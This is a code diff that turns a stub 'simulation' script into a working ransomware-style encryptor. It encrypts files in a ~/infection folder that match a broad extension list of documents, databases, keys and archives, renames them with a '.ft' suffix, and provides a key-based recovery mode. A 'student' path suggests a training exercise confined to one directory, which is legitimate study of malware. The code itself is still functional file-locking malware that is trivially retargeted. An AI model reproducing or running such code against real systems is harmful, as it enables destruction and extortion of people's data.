@@ -1,6 +1,32 @@
 #!/usr/bin/env python3
 
+from cryptography.fernet import Fernet, InvalidToken
+from pathlib import Path
 import argparse
+
+extensions = {
+    ".123", ".3dm", ".3ds", ".3g2", ".3gp", ".602", ".7z", ".accdb", ".aes",
+    ".ai", ".arc", ".asc", ".asf", ".asm", ".asp", ".avi", ".backup", ".bak",
+    ".bat", ".bmp", ".brd", ".bz2", ".c", ".cgm", ".class", ".cmd", ".cpp",
+    ".crt", ".cs", ".csr", ".csv", ".db", ".dbf", ".dch", ".der", ".dif",
+    ".dip", ".djvu", ".doc", ".docb", ".docm", ".docx", ".dot", ".dotm",
+    ".dotx", ".dwg", ".edb", ".eml", ".fla", ".flv", ".frm", ".gif", ".gpg",
+    ".gz", ".h", ".hwp", ".ibd", ".iso", ".jar", ".java", ".jpeg", ".jpg",
+    ".js", ".jsp", ".key", ".lay", ".lay6", ".ldf", ".m3u", ".m4u", ".max",
+    ".mdb", ".mdf", ".mid", ".mkv", ".mml", ".mov", ".mp3", ".mp4", ".mpeg",
+    ".mpg", ".msg", ".myd", ".myi", ".nef", ".odb", ".odg", ".odp", ".ods",
+    ".odt", ".onetoc2", ".ost", ".otg", ".otp", ".ots", ".ott", ".p12", ".paq",
+    ".pas", ".pdf", ".pem", ".pfx", ".php", ".pl", ".png", ".pot", ".potm",
+    ".potx", ".ppam", ".pps", ".ppsm", ".ppsx", ".ppt", ".pptm", ".pptx",
+    ".ps1", ".psd", ".pst", ".rar", ".raw", ".rb", ".rtf", ".sch", ".sh",
+    ".sldm", ".sldx", ".slk", ".sln", ".snt", ".sql", ".sqlite3", ".sqlitedb",
+    ".stc", ".std", ".sti", ".stw", ".suo", ".svg", ".swf", ".sxc", ".sxd",
+    ".sxi", ".sxm", ".sxw", ".tar", ".tbk", ".tgz", ".tif", ".tiff", ".txt",
+    ".uop", ".uot", ".vb", ".vbs", ".vcd", ".vdi", ".vmdk", ".vmx", ".vob",
+    ".vsd", ".vsdx", ".wav", ".wb2", ".wk1", ".wks", ".wma", ".wmv", ".xlc",
+    ".xlm", ".xls", ".xlsb", ".xlsm", ".xlsx", ".xlt", ".xltm", ".xltx",
+    ".xlw", ".zip"
+}
 
 VERSION = "1.0.0"
 
@@ -30,18 +56,92 @@ def parse_arguments():
 
     return parser.parse_args()
 
-
 def display_message(message, silent):
     if not silent:
         print(message)
 
 
+def encrypt_file(file, key, silent):
+
+    try:
+        with open(file, 'rb') as thefile:
+            content = thefile.read()
+    except OSError as error:
+        display_message(f"File error: {error}", silent)
+        return
+
+    content_encrypt = Fernet(key).encrypt(content)
+
+    try:
+        with open(file, 'wb') as thefile:
+            thefile.write(content_encrypt)
+    except OSError as error:
+        display_message(f"File error: {error}", silent)
+        return
+
+    display_message(f"File encrypted: {file.name}", silent)
+
+
+def decrypt_file(file, key, silent):
+
+    try:
+        with open(file, 'rb') as thefile:
+            content = thefile.read()
+    except OSError as error:
+        display_message(f"File error: {error}", silent)
+        return
+
+    try:
+        content_decrypt = Fernet(key).decrypt(content)
+    except InvalidToken:
+        display_message("Incorrect key or corrupted data.", silent)
+        return
+    except ValueError:
+        display_message("Invalid key format.", silent)
+        return
+
+    try:
+        with open(file, 'wb') as thefile:
+            thefile.write(content_decrypt)
+    except OSError as error:
+        display_message(f"File error: {error}", silent)
+        return
+
+    file.rename(file.with_suffix(""))
+    display_message(f"File recovered: {file.name}", silent)
+
+
 def main():
     args = parse_arguments()
+    path = Path.home() / "infection"
+    key = Fernet.generate_key()
 
-    if args.reverse is not None:
-        display_message("Recovery simulation mode.", args.silent)
+    if args.reverse is None:
+
+        display_message("Encryption mode selected.", args.silent)
+
+        with open("/home/student/thekey.key", "wb") as thekey:
+            thekey.write(key)
+
+        if not path.is_dir():
+            display_message("Directory not found.", args.silent)
+            return
+
+        for file in path.iterdir():
+            if file.suffix in extensions:
+                encrypt_file(file, key, args.silent)
+                file.rename(file.with_name(file.name + ".ft"))
+
     else:
-        display_message("Encryption simulation mode.", args.silent)
+        display_message("Recovery mode selected.", args.silent)
 
-main()
+        if not path.is_dir():
+            display_message("Directory not found.", args.silent)
+            return
+
+        for file in path.iterdir():
+            if file.suffix == '.ft':
+                decrypt_file(file, args.reverse, args.silent)
+
+if __name__ == "__main__":
+    main()
